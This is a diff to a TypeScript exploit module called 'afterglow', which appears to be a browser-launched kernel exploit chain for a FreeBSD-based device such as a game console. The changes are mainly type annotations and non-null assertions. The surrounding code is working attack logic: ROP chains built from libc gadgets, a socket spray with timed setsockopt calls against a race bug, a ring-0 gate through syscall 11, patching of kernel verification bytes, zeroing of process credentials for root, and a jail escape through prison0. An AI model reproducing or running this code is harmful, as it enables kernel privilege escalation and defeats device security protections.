@@ -33,6 +33,7 @@ const afterglow = (function () {
 
   for (const fw in OFFSETS) {
     const o = OFFSETS[fw]
+    if (!o) continue
     if (!o.boot || o.anchor === undefined || o.swap === undefined ||
         o.padding === undefined || o.veri === undefined || !o.mmap) continue
     KERNEL[fw] = {
@@ -177,7 +178,7 @@ const afterglow = (function () {
 
   function wrbuf (at: BigInt, bytes: Uint8Array | number[]) {
     const dv = mem.view(at)
-    for (let i = 0; i < bytes.length; i++) dv.setUint8(i, bytes[i] & 0xff)
+    for (let i = 0; i < bytes.length; i++) dv.setUint8(i, bytes[i]! & 0xff)
   }
 
   function unhex (s: string) {
@@ -227,13 +228,14 @@ const afterglow = (function () {
   function seedStubs () {
     const need: number[] = []
     for (const k in S) {
-      const n = S[k]
+      const n = (S as Record<string, number>)[k]
+      if (n === undefined) continue
       if (!syscalls.map.has(n) && !stubs[n]) need.push(n)
     }
     if (!need.length) return []
 
     const pending: Record<number, boolean> = {}
-    for (let i = 0; i < need.length; i++) pending[need[i]] = true
+    for (let i = 0; i < need.length; i++) pending[need[i]!] = true
 
     let left = need.length
     const limit = 0x40000
@@ -250,7 +252,7 @@ const afterglow = (function () {
     }
 
     const missing: number[] = []
-    for (let i = 0; i < need.length; i++) if (pending[need[i]]) missing.push(need[i])
+    for (let i = 0; i < need.length; i++) if (pending[need[i]!]) missing.push(need[i]!)
     return missing
   }
 
@@ -283,12 +285,12 @@ const afterglow = (function () {
     for (let i = 0; i < calls.length; i++) {
       insts.push(gadgets.POP_RAX_RET)
       insts.push(0)
-      const args = calls[i][1]
+      const args = calls[i]![1]
       for (let k = 0; k < args.length; k++) {
-        insts.push(regs[k])
-        insts.push(args[k])
+        insts.push(regs[k]!)
+        insts.push(args[k]!)
       }
-      insts.push(calls[i][0])
+      insts.push(calls[i]![0])
     }
     rop.execute(insts, mem.malloc(16), 16)
   }
@@ -311,7 +313,7 @@ const afterglow = (function () {
       wr4(info.at, 0x160)
       if (i32(sc(S.dynlib_get_info, rd4(plus(list.at, i * 4)), info.at)) !== 0) continue
       let nm = ''
-      for (let k = 8; k < 0x100 && info.u8[k] !== 0; k++) nm += String.fromCharCode(info.u8[k])
+      for (let k = 8; k < 0x100 && info.u8[k] !== 0; k++) nm += String.fromCharCode(info.u8[k]!)
       if (nm !== name) continue
       const b108 = qAt(info, 0x108)
       if (!isZero(b108)) { r.base = b108; r.at = '0x108'; return r }
@@ -341,7 +343,7 @@ const afterglow = (function () {
     let core = -1
     const allowed: number[] = []
     for (let b = 0; b < 128; b++) {
-      if ((mask.u8[b >> 3] >> (b & 7)) & 1) {
+      if ((mask.u8[b >> 3]! >> (b & 7)) & 1) {
         if (core < 0) core = b
         allowed.push(b)
       }
@@ -364,7 +366,7 @@ const afterglow = (function () {
       byte: function (b: number) { wr1(plus(this.at, this.n), b); this.n++; return this },
       hex: function (s: string) {
         const b = unhex(s)
-        for (let i = 0; i < b.length; i++) this.byte(b[i])
+        for (let i = 0; i < b.length; i++) this.byte(b[i]!)
         return this
       },
       dw: function (v: number) {
@@ -389,12 +391,12 @@ const afterglow = (function () {
       num: function (n: number | BigInt) { return this.slot(typeof n === 'number' ? q(n, 0) : n) },
       hole: function () { return this.slot(q(0, 0)) },
       where: function (i: number) { return plus(this.base, i * 8) },
-      gad: function (name: string) { return this.slot(this.g[name]) },
+      gad: function (name: string) { return this.slot(this.g[name]!) },
       point: function (hole: number, target: number) { this.fix.push([hole, target]) },
 
       seal: function () {
         for (let i = 0; i < this.fix.length; i++) {
-          pokeAt(this.buf, this.fix[i][0] * 8, this.where(this.fix[i][1]))
+          pokeAt(this.buf, this.fix[i]![0] * 8, this.where(this.fix[i]![1]))
         }
         this.gad('leave')
       },
@@ -438,6 +440,22 @@ const afterglow = (function () {
 
   // -------------------------------------------------------------- a shot
 
+  /* One attempt at the bug: the device handles it holds, and the two steps it takes. */
+  type Shooter = {
+    g: Record<string, BigInt>
+    fired: number
+    sprayed: number
+    devs: number[]
+    queues: number[]
+    armed: { kq: number, fd: number }[]
+    why: string | null
+    window: number
+    entries: number
+    sockaddr: ReturnType<typeof alloc>
+    hold: (path: string) => number
+    take: (build: (c: Chain) => void, room?: number) => number | null
+  }
+
   /* One attempt at the bug. */
   function shooter (gad: Record<string, BigInt>) {
     const s = {
@@ -451,9 +469,9 @@ const afterglow = (function () {
       window: 0,
       entries: 0,
       sockaddr: alloc(16)
-    }
+    } as Shooter
     const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1]
-    for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i]
+    for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i]!
 
     s.hold = function (path: string) {
       const fd = i32(sc(S.open, cstr(path).at, 0))
@@ -521,7 +539,7 @@ const afterglow = (function () {
 
       const body = alloc(TUNE.object)
       wipe(body, TUNE.object)
-      pokeAt(body, 0x38, this.g.pivot)
+      pokeAt(body, 0x38, this.g.pivot!)
       pokeAt(body, 0x58, frame.at)
 
       const req = alloc(40)
@@ -547,14 +565,14 @@ const afterglow = (function () {
       const groups: [BigInt, (BigInt | number)[]][][] = []
       if (stub) {
         const calls: [BigInt, (BigInt | number)[]][] = []
-        for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]])
+        for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i]!, 17, 128, req.at, 40]])
         for (let i = 0; i < calls.length; i += TUNE.batch) groups.push(calls.slice(i, i + TUNE.batch))
       }
 
       const t0 = Date.now()
       sc(S.close, doomed)
       if (stub) {
-        for (let i = 0; i < groups.length; i++) runMany(groups[i])
+        for (let i = 0; i < groups.length; i++) runMany(groups[i]!)
       }
       const t1 = Date.now()
       this.window = t1 - t0
@@ -564,7 +582,7 @@ const afterglow = (function () {
 
       this.sprayed = socks.length
       const r = arm()
-      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i])
+      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]!)
       say('    window ' + this.window + ' ms for ' + socks.length + ' setsockopt in ' +
         this.entries + ' entries')
       return r
@@ -579,8 +597,24 @@ const afterglow = (function () {
 
   // --------------------------------------------- ring 0 through syscall 11
 
+  /* The gate: one body buffer in the host page and the calls the chain makes through it. */
+  type Ring0 = {
+    at: BigInt
+    body: ReturnType<typeof codeAt>
+    begin: () => ReturnType<typeof codeAt>
+    run: () => boolean
+    out: () => BigInt
+    thread: () => BigInt | null
+    base: () => BigInt | null
+    copy: (dst: BigInt, src: BigInt, len: number, guarded: boolean) => boolean
+    read: (at: BigInt, len?: number) => Uint8Array | null
+    read_v: (at: BigInt) => BigInt | null
+    write: (at: BigInt, bytes: Uint8Array) => boolean
+    write_v: (at: BigInt, v: BigInt) => boolean
+  }
+
   function openRing0 (roomAt: BigInt) {
-    const r = { at: roomAt, body: codeAt(roomAt, BODY) }
+    const r = { at: roomAt, body: codeAt(roomAt, BODY) } as Ring0
 
     /* The gate is entered with rax = 0 (indirect syscall), rdi = 11, rsi = the body. */
     codeAt(roomAt, GATE).hex('4831c0').hex('4989ca').hex('0f05').hex('c3')
@@ -631,8 +665,8 @@ const afterglow = (function () {
     r.read_v = function (at: BigInt) {
       const s = this.read(at, 8)
       if (!s) return null
-      return q(s[0] + s[1] * 256 + s[2] * 65536 + s[3] * 16777216,
-        s[4] + s[5] * 256 + s[6] * 65536 + s[7] * 16777216)
+      return q(s[0]! + s[1]! * 256 + s[2]! * 65536 + s[3]! * 16777216,
+        s[4]! + s[5]! * 256 + s[6]! * 65536 + s[7]! * 16777216)
     }
 
     r.write = function (at: BigInt, bytes: Uint8Array) {
@@ -658,11 +692,11 @@ const afterglow = (function () {
   const OFF_STUB = 0x100; const OFF_DEVS = 0x110; const OFF_QUEUES = 0x170
   const RET0 = 0x00c3c031 // xor eax,eax ; ret
 
-  type Gate = ReturnType<typeof openRing0>
+  type Gate = Ring0
 
   function rehangRing0 (k: Gate, room: BigInt, ofs: BigInt, list: number[], from: BigInt, copy: BigInt) {
     if (!list.length || list.length > 256 || !from) return null
-    for (let i = 0; i < list.length; i++) wr4(plus(room, STAGE + i * 4), list[i])
+    for (let i = 0; i < list.length; i++) wr4(plus(room, STAGE + i * 4), list[i]!)
     const c = k.begin()
     c.hex('31c0') // moved = 0
     c.hex('48be').qw(plus(room, STAGE)) // rsi = the fd list
@@ -680,7 +714,7 @@ const afterglow = (function () {
 
   function countOffRing0 (k: Gate, room: BigInt, ofs: BigInt, list: number[], copy: BigInt) {
     if (!list.length || list.length > 256) return null
-    for (let i = 0; i < list.length; i++) wr4(plus(room, STAGE + i * 4), list[i])
+    for (let i = 0; i < list.length; i++) wr4(plus(room, STAGE + i * 4), list[i]!)
     const c = k.begin()
     c.hex('31c0')
     c.hex('48be').qw(plus(room, STAGE))
@@ -733,7 +767,7 @@ const afterglow = (function () {
     /* Taking the table from the first handle is wrong on a second run: that one already points at our copy, and every handle still on the original would then look foreign and be skipped. */
     const original = function (list: number[], copy: BigInt) {
       for (let i = 0; i < list.length; i++) {
-        const f = fileOf(list[i])
+        const f = fileOf(list[i]!)
         if (f && inHeap(f)) {
           const cur = k.read_v(plus(f, 0x08))
           if (cur && inText(cur) && !same(cur, copy)) return cur
@@ -748,10 +782,10 @@ const afterglow = (function () {
     const rehang = function (list: number[], from: BigInt | null, copy: BigInt) {
       let movedN = 0
       for (let i = 0; i < list.length; i++) {
-        const f = fileOf(list[i])
+        const f = fileOf(list[i]!)
         const cur = (f && inHeap(f)) ? k.read_v(plus(f, 0x08)) : null
         if (cur && same(cur, copy)) movedN++
-        else if (cur && from && same(cur, from) && k.write_v(plus(f, 0x08), copy)) movedN++
+        else if (cur && from && same(cur, from) && k.write_v(plus(f!, 0x08), copy!)) movedN++
       }
       return movedN
     }
@@ -780,7 +814,7 @@ const afterglow = (function () {
     /* A neutralised close entry is not the whole story: exit1() also runs knote_fdclose() for every descriptor, and that does not go through fo_close. */
     let notes = 0
     for (let i = 0; i < queues.length; i++) {
-      const f = fileOf(queues[i])
+      const f = fileOf(queues[i]!)
       if (!f || !inHeap(f)) continue
       const kq = k.read_v(f) // f_data sits at the front
       if (!kq || !inHeap(kq)) continue
@@ -794,7 +828,7 @@ const afterglow = (function () {
     if (left === null) {
       left = 0
       for (let i = 0; i < devs.length; i++) {
-        const f = fileOf(devs[i])
+        const f = fileOf(devs[i]!)
         const cur = (f && inHeap(f)) ? k.read_v(plus(f, 0x08)) : null
         if (!(cur && same(cur, dtab))) left++
       }
@@ -897,7 +931,7 @@ const afterglow = (function () {
   function twoBytes (b: Uint8Array | null) {
     if (!b) return 'unreadable'
     const hex = function (v: number) { return ('0' + v.toString(16)).slice(-2) }
-    return hex(b[0]) + ' ' + hex(b[1])
+    return hex(b[0]!) + ' ' + hex(b[1]!)
   }
 
   function veriPatches (k: Gate, kbase: BigInt) {
@@ -908,7 +942,7 @@ const afterglow = (function () {
     to[1] = 0x00
     let done = 0
     for (let i = 0; i < list.length; i++) {
-      const p = list[i]
+      const p = list[i]!
       const at = plus(kbase, p.at)
       const have = twoBytes(k.read(at, 2))
       if (have === 'eb 00') {
@@ -984,8 +1018,8 @@ const afterglow = (function () {
 
       const gad: Record<string, BigInt> = {}
       for (const name in GADGETS) {
-        const want = unhex(GADGETS[name][1])
-        const at = plus(libc, GADGETS[name][0])
+        const want = unhex(GADGETS[name]![1])
+        const at = plus(libc, GADGETS[name]![0])
         if (!sameBytes(rdbuf(at, want.length), want)) {
           return finish('[0] gadget ' + name + ' is missing -- not the libc build we know')
         }
@@ -1045,7 +1079,7 @@ const afterglow = (function () {
         let best: number | null = null
         let top = 0; let second = 0
         for (const b in tally) {
-          const n = tally[b]
+          const n = tally[b]!
           if (n > top) { second = top; best = Number(b); top = n } else if (n > second) second = n
         }
         if (best !== null && top > second) voted = q(best + K.anchor, 0xffffffff)
@@ -1079,8 +1113,8 @@ const afterglow = (function () {
       let probe = -1
       let node = ''
       for (let i = 0; i < PROBE_NODES.length && probe < 0; i++) {
-        probe = i32(sc(S.open, cstr(PROBE_NODES[i]).at, 0))
-        if (probe >= 0) node = PROBE_NODES[i]
+        probe = i32(sc(S.open, cstr(PROBE_NODES[i]!).at, 0))
+        if (probe >= 0) node = PROBE_NODES[i]!
       }
       if (probe < 0) return finish('[2] no device node opened for the probe descriptor')
 
@@ -1099,9 +1133,9 @@ const afterglow = (function () {
       wipe(ftab, 0x100)
 
       const r2 = shot.take(function (c) {
-        c.slot(kat(K.swap_rbp))
+        c.slot(kat(K!.swap_rbp))
         c.save_rax(note.at)
-        c.slot(kat(K.swap_rbp))
+        c.slot(kat(K!.swap_rbp))
         c.load_rax(note.at)
         c.follow(0)
         c.follow(-0x148) // thread
@@ -1141,9 +1175,9 @@ const afterglow = (function () {
       }
 
       const r2b = shot.take(function (c) {
-        c.slot(kat(K.swap_rbp))
+        c.slot(kat(K!.swap_rbp))
         c.save_rax(note.at)
-        c.slot(kat(K.swap_rbp))
+        c.slot(kat(K!.swap_rbp))
         c.load_rax(note.at)
         c.follow(0)
         c.follow(-0x148) // thread
@@ -1267,7 +1301,7 @@ const afterglow = (function () {
 
       const z4 = new Uint8Array([0, 0, 0, 0])
       const credOffs = [0x04, 0x08, 0x0c, 0x14]
-      for (let i = 0; i < credOffs.length; i++) k.write(plus(ucred, credOffs[i]), z4)
+      for (let i = 0; i < credOffs.length; i++) k.write(plus(ucred, credOffs[i]!), z4)
       k.write(plus(ucred, 0x10), new Uint8Array([1, 0, 0, 0])) // cr_ngroups
 
       const prison0 = k.read_v(kat(K.prison0))
@@ -1327,8 +1361,8 @@ const afterglow = (function () {
       const mask = alloc(16)
       wipe(mask, 16)
       for (let i = 0; i < LAST_ALLOWED.length; i++) {
-        const c = LAST_ALLOWED[i]
-        mask.u8[c >> 3] = mask.u8[c >> 3] | (1 << (c & 7))
+        const c = LAST_ALLOWED[i]!
+        mask.u8[c >> 3]! = mask.u8[c >> 3]! | (1 << (c & 7))
       }
       try { cores = i32(sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at)) === 0 } catch (e) { cores = false }
     }
